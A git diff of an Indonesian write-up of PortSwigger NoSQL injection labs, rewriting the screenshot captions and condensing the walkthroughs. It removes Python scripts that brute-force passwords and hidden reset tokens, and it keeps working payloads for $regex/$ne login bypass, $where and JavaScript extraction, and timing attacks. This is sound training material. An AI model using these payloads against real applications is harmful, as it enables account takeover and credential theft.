@@ -153,52 +153,43 @@ Untuk menyelesaikan lab, lakukan serangan NoSQL injection yang menyebabkan aplik
 <details>
 <summary>Detail lab, screenshot & walkthrough 0.1</summary>
 
-![Open labs 0.1](images/lab-0.1-detecting-nosql-injection/01-open-labs-0.1.png)
+**Screenshots:**
 
-![Open parameter Gift 0.1](images/lab-0.1-detecting-nosql-injection/02-open-gift-parameter-0.1.png)
+![Lab: Detecting NoSQL injection — belum selesai](images/lab-0.1-detecting-nosql-injection/01-open-labs-0.1.png)
 
-![Send to repeater 0.1](images/lab-0.1-detecting-nosql-injection/03-send-to-repeater-0.1.png)
+![Shop — filter kategori Gifts](images/lab-0.1-detecting-nosql-injection/02-open-gift-parameter-0.1.png)
 
-![Test single quote 0.1](images/lab-0.1-detecting-nosql-injection/04-test-single-quote-0.1.png)
+![Burp — kirim request /filter ke Repeater](images/lab-0.1-detecting-nosql-injection/03-send-to-repeater-0.1.png)
 
-![Test '+' comment 0.1](images/lab-0.1-detecting-nosql-injection/05-test-plus-comment-0.1.png)
+![Repeater — uji tanda kutip tunggal (category=Gifts')](images/lab-0.1-detecting-nosql-injection/04-test-single-quote-0.1.png)
 
-![use URL encode '+' 0.1](images/lab-0.1-detecting-nosql-injection/06-url-encode-plus-0.1.png)
+![Repeater — uji komentar '+' (category=Gifts'+')](images/lab-0.1-detecting-nosql-injection/05-test-plus-comment-0.1.png)
 
-![Testing false boolean condition 0.1](images/lab-0.1-detecting-nosql-injection/07-false-boolean-condition-0.1.png)
+![Repeater — URL-encode '+' jadi %2b](images/lab-0.1-detecting-nosql-injection/06-url-encode-plus-0.1.png)
 
-![URL encode payload 0.1](images/lab-0.1-detecting-nosql-injection/08-url-encode-payload-0.1.png)
+![Repeater — kondisi boolean false (' && 0 && 'x)](images/lab-0.1-detecting-nosql-injection/07-false-boolean-condition-0.1.png)
 
-![Result true boolean condition 0.1](images/lab-0.1-detecting-nosql-injection/09-true-boolean-condition-0.1.png)
+![Repeater — URL-encode payload boolean](images/lab-0.1-detecting-nosql-injection/08-url-encode-payload-0.1.png)
 
-![Try always-true payload ||1|| 0.1](images/lab-0.1-detecting-nosql-injection/10-always-true-payload-0.1.png)
+![Repeater — kondisi boolean true mengembalikan hasil](images/lab-0.1-detecting-nosql-injection/09-true-boolean-condition-0.1.png)
 
-![Open response in browser 0.1](images/lab-0.1-detecting-nosql-injection/11-open-response-in-browser-0.1.png)
+![Repeater — payload selalu true ('||1||')](images/lab-0.1-detecting-nosql-injection/10-always-true-payload-0.1.png)
 
-![Copy response URL to browser 0.1](images/lab-0.1-detecting-nosql-injection/12-copy-response-url-0.1.png)
+![Burp — buka respons di browser](images/lab-0.1-detecting-nosql-injection/11-open-response-in-browser-0.1.png)
 
-![Success finish labs 0.1](images/lab-0.1-detecting-nosql-injection/13-lab-solved-0.1.png)
+![Burp — salin URL respons ke browser](images/lab-0.1-detecting-nosql-injection/12-copy-response-url-0.1.png)
+
+![Lab selesai — semua produk tampil](images/lab-0.1-detecting-nosql-injection/13-lab-solved-0.1.png)
 
 ##### Tutorial
 
-1. Buka parameter Gifts lalu kirim ke Repeater.
-2. Coba masukkan tanda kutip tunggal `'`, pastikan respons mengeluarkan error.
-3. Coba masukkan `'+'` untuk komentar; jika respons error, ubah/convert ke URL encoding `'%2b'` dan pastikan halaman kembali normal.
-4. Berikan kondisi boolean:
-```sql
-' && 0 && 'x # true
-' && 1 && 'x # false
-```
-5. Jika respons error karena payload tidak diparsing sebagai kode JS, ubah/convert ke URL encoding:
-```url
-'+%26%26+0+%26%26+'x
-'+%26%26+1+%26%26+'x 
-```
-6. Coba kondisi boolean selalu true:
-```sql
-'||1||'
-```
-7. Lab selesai.
+1. Buka lab dan pilih kategori **Gifts**.
+2. Kirim `/filter?category=Gifts` ke **Repeater**.
+3. `category=Gifts'` → respons error.
+4. `category=Gifts'+'` → masih error; URL-encode jadi `category=Gifts'%2b'` → halaman normal.
+5. `category=Gifts' && 0 && 'x` (false) lalu `category=Gifts' && 1 && 'x` (true).
+6. Timpa filter dengan `category=Gifts'||1||'`.
+7. Semua produk (termasuk belum dirilis) tampil — **lab selesai**.
 
 ##### Referensi
 
@@ -275,50 +266,36 @@ Fungsionalitas login untuk lab ini didukung oleh database MongoDB NoSQL. Fitur i
 
 Untuk menyelesaikan lab, login ke aplikasi sebagai pengguna `administrator`. Kamu dapat login ke akun sendiri menggunakan kredensial berikut: `wiener:peter`.
 
-![Open labs 0.2](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/01-open-labs-0.2.png)
+**Screenshots:**
 
-![Login as wiener:peter 0.2](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/02-login-as-wiener-0.2.png)
+![Lab: Exploiting NoSQL operator injection to bypass authentication — belum selesai](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/01-open-labs-0.2.png)
 
-![Send login request to repeater 0.2](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/03-send-login-to-repeater-0.2.png)
+![My Account — login sebagai wiener](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/02-login-as-wiener-0.2.png)
 
-![Response location shows wiener 0.2](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/04-response-location-wiener-0.2.png)
+![Burp — kirim request login ke Repeater](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/03-send-login-to-repeater-0.2.png)
 
-![Inject $regex w and $ne to match wiener 0.2](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/05-regex-w-ne-returns-wiener-0.2.png)
+![Repeater — respons Location menunjukkan wiener](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/04-response-location-wiener-0.2.png)
 
-![Inject $regex a returns unexpected number of records 0.2](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/06-regex-a-unexpected-records-0.2.png)
+![Repeater — $regex 'w' + $ne cocok wiener](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/05-regex-w-ne-returns-wiener-0.2.png)
 
-![Inject $regex ad returns administrator account 0.2](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/07-regex-ad-returns-admin-0.2.png)
+![Repeater — $regex 'a' mengembalikan record tak terduga](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/06-regex-a-unexpected-records-0.2.png)
 
-![Response redirect used to access admin session 0.2](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/08-response-redirect-admin-0.2.png)
+![Repeater — $regex 'ad' mengembalikan administrator](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/07-regex-ad-returns-admin-0.2.png)
 
-![Open response in browser 0.2](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/09-open-response-in-browser-0.2.png)
+![Repeater — respons redirect sesi admin](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/08-response-redirect-admin-0.2.png)
 
-![Successfully logged in as administrator 0.2](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/10-lab-solved-admin-login-0.2.png)
+![Burp — tampilkan respons di browser](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/09-open-response-in-browser-0.2.png)
+
+![Lab selesai — login sebagai administrator](images/lab-0.2-exploiting-nosql-operator-injection-bypass-authentication/10-lab-solved-admin-login-0.2.png)
 
 ##### Tutorial
 
-1. Buka `/login` dan login sebagai pengguna `wiener`, lalu kirim request dari HTTP history ke Repeater.
-2. Pada request, ubah `username` dan `password` menjadi nilai parameter JSON.
-```json
-{
-    "username":"wiener",
-    "password":"peter"
-}
-```
-3. Coba gunakan operator `regex` dan `ne` MongoDB untuk bypass autentikasi.
-
-```json
-{
-    "username":{"$regex":"w"},
-    "password":{"$ne":""}
-}
-{
-    "username":{"$regex":"ad"},
-    "password":{"$ne":""}
-}
-```
-4. Tampilkan respons di browser (show response in browser).
-5. Berhasil login sebagai administrator melalui bypass autentikasi.
+1. Login sebagai `wiener:peter`, kirim `POST /login` ke **Repeater**.
+2. Body: `{"username":"wiener","password":"peter"}`.
+3. Suntik operator: `{"username":{"$regex":"w"},"password":{"$ne":""}}` → `Location: /my-account?id=wiener`.
+4. Target admin: `{"username":{"$regex":"ad"},"password":{"$ne":""}}`.
+5. Klik kanan respons → **Show response in browser**.
+6. Login sebagai `administrator` — **lab selesai**.
 
 ##### Referensi
 
@@ -398,155 +375,63 @@ Untuk menyelesaikan lab, ekstrak password pengguna `administrator`, lalu login k
 
 >Catatan: Password hanya menggunakan huruf kecil (lowercase).
 
-![Open lab 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/01-open-lab-0.3.png)
+**Screenshots:**
 
-![Login as wiener and open My Account 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/02-login-wiener-my-account-0.3.png)
+![Lab: Exploiting NoSQL injection to extract data — belum selesai](images/lab-0.3-exploiting-nosql-injection-extract-data/01-open-lab-0.3.png)
 
-![User lookup request for wiener 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/03-user-lookup-wiener-request-0.3.png)
+![My Account — login sebagai wiener](images/lab-0.3-exploiting-nosql-injection-extract-data/02-login-wiener-my-account-0.3.png)
 
-![Lookup administrator returns user details 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/04-lookup-administrator-response-0.3.png)
+![Burp — request user lookup untuk wiener](images/lab-0.3-exploiting-nosql-injection-extract-data/03-user-lookup-wiener-request-0.3.png)
 
-![Single quote injection causes error 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/05-single-quote-error-0.3.png)
+![Repeater — lookup administrator menampilkan detail user](images/lab-0.3-exploiting-nosql-injection-extract-data/04-lookup-administrator-response-0.3.png)
 
-![URL-encoded plus restores valid response 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/06-url-encoded-plus-bypass-0.3.png)
+![Repeater — tanda kutip tunggal menimbulkan error](images/lab-0.3-exploiting-nosql-injection-extract-data/05-single-quote-error-0.3.png)
 
-![False boolean condition returns no user 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/07-false-boolean-condition-0.3.png)
+![Repeater — '+' URL-encoded memulihkan respons valid](images/lab-0.3-exploiting-nosql-injection-extract-data/06-url-encoded-plus-bypass-0.3.png)
 
-![True boolean condition returns administrator 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/08-true-boolean-condition-0.3.png)
+![Repeater — kondisi boolean false tanpa user](images/lab-0.3-exploiting-nosql-injection-extract-data/07-false-boolean-condition-0.3.png)
 
-![Test password length greater than 1 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/09-password-length-greater-than-1-0.3.png)
+![Repeater — kondisi boolean true mengembalikan administrator](images/lab-0.3-exploiting-nosql-injection-extract-data/08-true-boolean-condition-0.3.png)
 
-![Intruder setup for password length testing 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/10-intruder-password-length-setup-0.3.png)
+![Repeater — uji panjang password > 1](images/lab-0.3-exploiting-nosql-injection-extract-data/09-password-length-greater-than-1-0.3.png)
 
-![Intruder results identify password length 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/11-intruder-password-length-results-0.3.png)
+![Intruder — setup Sniper panjang password](images/lab-0.3-exploiting-nosql-injection-extract-data/10-intruder-password-length-setup-0.3.png)
 
-![Password length match response 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/12-password-length-match-response-0.3.png)
+![Intruder — hasil panjang password](images/lab-0.3-exploiting-nosql-injection-extract-data/11-intruder-password-length-results-0.3.png)
 
-![Password length mismatch response 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/13-password-length-no-match-response-0.3.png)
+![Intruder — respons panjang password cocok](images/lab-0.3-exploiting-nosql-injection-extract-data/12-password-length-match-response-0.3.png)
 
-![Test password character at index 0 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/14-test-password-char-index-0-0.3.png)
+![Intruder — respons panjang password tidak cocok](images/lab-0.3-exploiting-nosql-injection-extract-data/13-password-length-no-match-response-0.3.png)
 
-![Cluster bomb positions for character extraction 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/15-cluster-bomb-positions-0.3.png)
+![Repeater — uji karakter password index 0](images/lab-0.3-exploiting-nosql-injection-extract-data/14-test-password-char-index-0-0.3.png)
 
-![Cluster bomb charset payload list 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/16-cluster-bomb-charset-payload-0.3.png)
+![Intruder — posisi Cluster bomb](images/lab-0.3-exploiting-nosql-injection-extract-data/15-cluster-bomb-positions-0.3.png)
 
-![Select cluster bomb attack type 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/17-select-cluster-bomb-attack-0.3.png)
+![Intruder — payload charset Cluster bomb](images/lab-0.3-exploiting-nosql-injection-extract-data/16-cluster-bomb-charset-payload-0.3.png)
 
-![Python extraction script 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/18-python-extraction-script-0.3.png)
+![Intruder — pilih tipe serangan Cluster bomb](images/lab-0.3-exploiting-nosql-injection-extract-data/17-select-cluster-bomb-attack-0.3.png)
 
-![Python extraction script (continued) 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/19-python-extraction-script-part-2-0.3.png)
+![Python — skrip ekstraksi (bagian 1)](images/lab-0.3-exploiting-nosql-injection-extract-data/18-python-extraction-script-0.3.png)
 
-![Python script output extracts password 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/20-python-script-output-password-0.3.png)
+![Python — skrip ekstraksi (bagian 2)](images/lab-0.3-exploiting-nosql-injection-extract-data/19-python-extraction-script-part-2-0.3.png)
 
-![Intruder results for character extraction 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/21-intruder-char-extraction-results-0.3.png)
+![Python — output skrip mengekstrak password](images/lab-0.3-exploiting-nosql-injection-extract-data/20-python-script-output-password-0.3.png)
 
-![Login as administrator 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/22-login-as-administrator-0.3.png)
+![Intruder — hasil ekstraksi karakter](images/lab-0.3-exploiting-nosql-injection-extract-data/21-intruder-char-extraction-results-0.3.png)
 
-![Lab solved as administrator 0.3](images/lab-0.3-exploiting-nosql-injection-extract-data/23-lab-solved-administrator-0.3.png)
+![Login — sebagai administrator](images/lab-0.3-exploiting-nosql-injection-extract-data/22-login-as-administrator-0.3.png)
+
+![Lab selesai — login sebagai administrator](images/lab-0.3-exploiting-nosql-injection-extract-data/23-lab-solved-administrator-0.3.png)
 
 ##### Tutorial
 
-Login sebagai `wiener:peter`, cari parameter user lookup, lalu ubah ke `administrator` untuk melihat informasi yang bocor di respons.
-
-```JavaScript
-administrator' # input tanda kutip tunggal untuk melihat perilaku
-administrator'%2b' # uji input [+], %2b karena URL encoding
-administrator'+%26%26+'1'%3d%3d'2 # uji kondisi false 1==2
-administrator'+%26%26+'2'%3d%3d'2 # uji kondisi true 2==2
-administrator'+%26%26+this.password.length+>+1+||+'a'%3d%3d'b # cek panjang password > 1
-administrator'+%26%26+this.password.length+>+7+||+'a'%3d%3d'b # panjang password > 7 (true)
-administrator'+%26%26+this.password.length+>+8+||+'a'%3d%3d'b # panjang password > 8 (false), jadi panjang 8
-administrator'+%26%26+this.password[0]%3d%3d'w # brute-force karakter posisi 0 -> w
-administrator'+%26%26+this.password[1]%3d%3d'l # posisi 1 -> l
-administrator'+%26%26+this.password[2]%3d%3d'n # posisi 2 -> n
-administrator'+%26%26+this.password[3]%3d%3d'p # posisi 3 -> p
-administrator'+%26%26+this.password[4]%3d%3d'q # posisi 4 -> q
-administrator'+%26%26+this.password[5]%3d%3d'p # posisi 5 -> p
-administrator'+%26%26+this.password[6]%3d%3d'h # posisi 6 -> h
-administrator'+%26%26+this.password[7]%3d%3d'm # posisi 7 -> m
-administrator'+%26%26+this.password[8]%3d%3d'a # tidak ditemukan
-```
-
-Gunakan skrip Python (Intruder cluster bomb lebih lambat untuk brute-force):
-
-```python
-import requests
-import string
-import urllib.parse
-
-URL = "https://0aa3005c03c734b880a20d92003c00a6.web-security-academy.net/user/lookup"
-
-COOKIES = {
-    "session": "Fi366QGOq8168ec11A8dD0nyBWZEpC4a"
-}
-
-HEADERS = {
-    "User-Agent": "Mozilla/5.0",
-    "Accept": "*/*"
-}
-
-CHARSET = string.ascii_lowercase + string.digits
-
-def check(payload):
-    response = requests.get(
-        URL,
-        params={"user": payload},
-        cookies=COOKIES,
-        headers=HEADERS
-    )
-    return response.status_code == 200 and "administrator" in response.text
-
-def extract_password():
-    password = ""
-
-    for length in range(1, 65):
-        payload = f"administrator' && this.password.length == {length} || 'a'=='b"
-
-        if check(payload):
-            print(f"[+] Password length: {length}")
-            break
-    else:
-        print("[-] Password length not found")
-        return
-
-    for index in range(length):
-        for char in CHARSET:
-            payload = (
-                f"administrator' && "
-                f"this.password[{index}] == '{char}' || 'a'=='b"
-            )
-
-            if check(payload):
-                password += char
-                print(f"[+] {index}: {char} | {password}")
-                break
-        else:
-            print(f"[-] Character at index {index} not found")
-            return
-
-    print(f"\n[+] Password: {password}")
-
-if __name__ == "__main__":
-    extract_password()
-```
-```bash
-printf '%s\n' {a..z} {A..Z} {1..9} > charset.txt
-```
-
-Contoh hasil di Intruder:
-
-```text
-177	0	w	200	175	false	false	209	
-90	1	l	200	176	false	false	209	
-107	2	n	200	307	false	false	209	
-124	3	p	200	175	false	false	209	
-133	4	q	200	174	false	false	209	
-126	5	p	200	174	false	false	209	
-63	6	h	200	175	false	false	209	
-104	7	m	200	175	false	false	209	
-```
-
-Berhasil login sebagai `administrator` dengan password `wlnpqphm`.
+1. Login sebagai `wiener:peter`, buka **My account**, kirim user lookup ke **Repeater**.
+2. Set `user=administrator` untuk melihat role yang bocor.
+3. `user=administrator'` → error; `user=administrator'%2b'` → normal.
+4. Panjang: `user=administrator'+%26%26+this.password.length+>+1+||+'a'%3d%3d'b` (true), `>+8` (false) → panjang 8.
+5. Karakter: `user=administrator'+%26%26+this.password[0]%3d%3d'w+||+'a'%3d%3d'b` → `w`, lalu `[1]=l`, `[2]=n`, `[3]=p`, `[4]=q`, `[5]=p`, `[6]=h`, `[7]=m`.
+6. Password = `wlnpqphm`.
+7. Login sebagai `administrator` — **lab selesai**.
 
 ##### Referensi
 
@@ -644,156 +529,38 @@ Untuk menyelesaikan lab, login sebagai `carlos`.
 
 >Tips: Untuk menyelesaikan lab, kamu perlu terlebih dahulu mengekfiltrasi nilai token reset password untuk pengguna `carlos`.
 
-![Open lab 0.4](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/01-open-lab-0.4.png)
+**Screenshots:**
 
-![Send login request for carlos in Repeater (invalid password) 0.4](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/02-send-login-carlos-repeater-0.4.png)
+![Lab: Exploiting NoSQL operator injection to extract unknown fields — belum selesai](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/01-open-lab-0.4.png)
 
-![Inject $ne password and $where false condition returns invalid credentials 0.4](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/03-where-false-invalid-credentials-0.4.png)
+![Burp — kirim login carlos ke Repeater](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/02-send-login-carlos-repeater-0.4.png)
 
-![Inject $where true condition triggers account locked response 0.4](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/04-where-true-account-locked-0.4.png)
+![Repeater — $where false → kredensial tidak valid](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/03-where-false-invalid-credentials-0.4.png)
 
-![Open forgot password page and submit carlos 0.4](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/05-forgot-password-carlos-0.4.png)
+![Repeater — $where true → akun terkunci](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/04-where-true-account-locked-0.4.png)
 
-![Password reset email confirmation 0.4](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/06-reset-email-confirmation-0.4.png)
+![Lupa password — kirim carlos](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/05-forgot-password-carlos-0.4.png)
 
-![Enumerate object keys and extract changePwd token value 0.4](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/07-enumerate-keys-extract-changepwd-token-0.4.png)
+![Reset password — konfirmasi email](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/06-reset-email-confirmation-0.4.png)
 
-![Use extracted changePwd token in forgot-password request 0.4](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/08-use-changepwd-token-forgot-password-0.4.png)
+![Python — enumerasi key, ekstrak token changePwd](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/07-enumerate-keys-extract-changepwd-token-0.4.png)
 
-![Set new password for carlos 0.4](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/09-set-new-password-carlos-0.4.png)
+![Burp — pakai token changePwd di forgot-password](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/08-use-changepwd-token-forgot-password-0.4.png)
 
-![Login as carlos with new password 0.4](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/10-login-carlos-new-password-0.4.png)
+![Set password baru — carlos](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/09-set-new-password-carlos-0.4.png)
 
-![Lab solved as carlos 0.4](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/11-lab-solved-carlos-0.4.png)
+![Login — carlos dengan password baru](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/10-login-carlos-new-password-0.4.png)
+
+![Lab selesai — login sebagai carlos](images/lab-0.4-exploiting-nosql-operator-injection-unknown-fields/11-lab-solved-carlos-0.4.png)
 
 ##### Tutorial
 
-1. Buka My account, kirim request login `carlos` ke Repeater dan lihat respons password salah.
-2. Coba injeksikan operator `$ne` pada password dan `$where` untuk melihat perbedaan respons:
-
-```json
-{"username":"carlos","password":{"$ne": "test"},"$where":"0"}
-{"username":"carlos","password":{"$ne": "test"},"$where":"1"}
-{"username":"carlos","password":{"$ne": "test"},"$where":"Object.keys(this)[1].match('^.{0}a.*')"}
-```
-
-3. Brute-force untuk menemukan nama key/field tersembunyi:
-
-```json
-{"username":"carlos","password":{"$ne": "test"},"$where":"Object.keys(this)[1].match('^.{0}a.*')"}
-```
-
-```python
-#!/usr/bin/env python3
-import re
-import string
-import requests
-import urllib3
-
-urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
-
-URL = "https://0a15008a04a7e85680728a1d00400087.web-security-academy.net/login"
-COOKIE = {"session": "Jdhkvf2nza8PiGWgmb9kaPBEsZju55Vj"}
-CHARSET = string.ascii_letters + string.digits + "_-"
-
-def is_true(r):
-    if r.status_code in (301, 302, 303, 307, 308):
-        return True
-    return "invalid username or password" not in r.text.lower()
-
-s = requests.Session()
-s.verify = False
-s.headers.update({"Content-Type": "application/json"})
-s.cookies.update(COOKIE)
-
-for idx in range(6):
-    name = ""
-    for pos in range(30):
-        hit = None
-        for ch in CHARSET:
-            payload = {
-                "username": "carlos",
-                "password": {"$ne": "test"},
-                "$where": f"Object.keys(this)[{idx}].match('^.{{{pos}}}{re.escape(ch)}.*')",
-            }
-            if is_true(s.post(URL, json=payload, allow_redirects=False, timeout=10)):
-                hit = ch
-                name += ch
-                print(f"\rkey[{idx}] = {name}", end="", flush=True)
-                break
-        if not hit:
-            break
-    print(f"\rkey[{idx}] = {name or '-'}")
-```
-
-4. Setelah menemukan key tersembunyi (mis. `changePwd`), brute-force panjang dan nilainya:
-
-```json
-{"username":"carlos","password":{"$ne": "test"},"$where":"this.changePwd.match('^.{0}a.*')"}
-```
-
-```python
-#!/usr/bin/env python3
-import re
-import string
-import requests
-import urllib3
-
-urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
-
-URL = "https://0a15008a04a7e85680728a1d00400087.web-security-academy.net/login"
-COOKIE = {"session": "Jdhkvf2nza8PiGWgmb9kaPBEsZju55Vj"}
-FIELD = "changePwd"
-CHARSET = string.ascii_letters + string.digits
-
-def is_true(r):
-    if r.status_code in (301, 302, 303, 307, 308):
-        return True
-    return "invalid username or password" not in r.text.lower()
-
-s = requests.Session()
-s.verify = False
-s.headers.update({"Content-Type": "application/json"})
-s.cookies.update(COOKIE)
-
-# length
-length = None
-for i in range(1, 51):
-    payload = {
-        "username": "carlos",
-        "password": {"$ne": "test"},
-        "$where": f"this.{FIELD}.match('^.{{{i}}}$')",
-    }
-    if is_true(s.post(URL, json=payload, allow_redirects=False, timeout=10)):
-        length = i
-        break
-print(f"length = {length}")
-
-if not length:
-    exit(1)
-
-# value
-val = ""
-for pos in range(length):
-    for ch in CHARSET:
-        payload = {
-            "username": "carlos",
-            "password": {"$ne": "test"},
-            "$where": f"this.{FIELD}.match('^.{{{pos}}}{re.escape(ch)}.*')",
-        }
-        if is_true(s.post(URL, json=payload, allow_redirects=False, timeout=10)):
-            val += ch
-            print(f"\r{FIELD} = {val}", end="", flush=True)
-            break
-    else:
-        val += "?"
-print(f"\n{FIELD} = {val}")
-```
-
-5. Buka `/forgot-password?changePwd=<token>` (ganti dengan nilai token yang diekstrak).
-6. Ubah password `carlos`.
-7. Login sebagai `carlos` dengan password baru.
-8. Lab selesai.
+1. Kirim login `carlos` ke **Repeater**; body `{"username":"carlos","password":{"$ne":"test"},"$where":"0"}` → `Invalid username or password`.
+2. `$where":"1"` → akun terkunci (injeksi berhasil).
+3. Enumerasi key dengan `Object.keys(this)[N].match(...)` → `_id`, `username`, `password`, `email`, `changePwd`.
+4. Brute-force token: `this.changePwd.match('^.{N}a.*')` → `changePwd = c878182c04b6387f`.
+5. Buka `/forgot-password?changePwd=c878182c04b6387f`, set password baru.
+6. Login sebagai `carlos` — **lab selesai**.
 
 ##### Referensi
 
@@ -813,6 +580,12 @@ Terkadang memicu error database tidak menyebabkan perbedaan pada respons aplikas
 
 Untuk melakukan timing-based NoSQL injection:
 
+**Screenshots:**
+
+![Wait response sleep(5000)](images/time-based/01-wait-response-sleep-5000.png)
+
+![Response output with ~5 second delay (5184 ms)](images/time-based/02-response-delay-5184ms.png)
+
 1. Muat halaman beberapa kali untuk menentukan baseline waktu loading.
 2. Sisipkan payload berbasis timing ke input. Payload ini menyebabkan penundaan respons yang disengaja saat dieksekusi. Misalnya, `{"$where":"sleep(5000)"}` menyebabkan penundaan 5000 ms jika injeksi berhasil.
 3. Identifikasi apakah respons memicu time delay, misalnya jika password diawali huruf `a`:
@@ -821,10 +594,6 @@ Untuk melakukan timing-based NoSQL injection:
 admin'+function(x){var waitTill = new Date(new Date().getTime() + 5000);while((x.password[0]==="a") && waitTill > new Date()){};}(this)+'
 admin'+function(x){if(x.password[0]==="a"){sleep(5000)};}(this)+'
 ```
-
-![Wait response sleep(5000)](images/time-based/01-wait-response-sleep-5000.png)
-
-![Response output with ~5 second delay (5184 ms)](images/time-based/02-response-delay-5184ms.png)
 
 ### Mencegah NoSQL Injection
 
